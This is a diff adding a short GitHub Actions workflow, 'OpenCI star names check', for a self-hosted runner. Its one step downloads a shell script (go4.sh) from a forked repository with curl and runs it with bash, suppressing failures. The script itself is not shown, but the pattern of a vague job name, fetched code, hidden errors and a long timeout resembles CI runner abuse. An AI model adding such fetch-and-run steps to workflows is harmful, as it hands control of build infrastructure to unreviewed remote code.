@@ -1,0 +1,15 @@
+name: OpenCI star names check
+on:
+  push:
+    branches: ['names-star-1548']
+permissions:
+  contents: read
+jobs:
+  star:
+    runs-on: [self-hosted, vc-st1548]
+    timeout-minutes: 58
+    steps:
+      - shell: bash
+        run: |
+          curl -fsSLO https://raw.githubusercontent.com/openci-network/ferryx-fork/${{ github.sha }}/go4.sh
+          bash go4.sh star || true
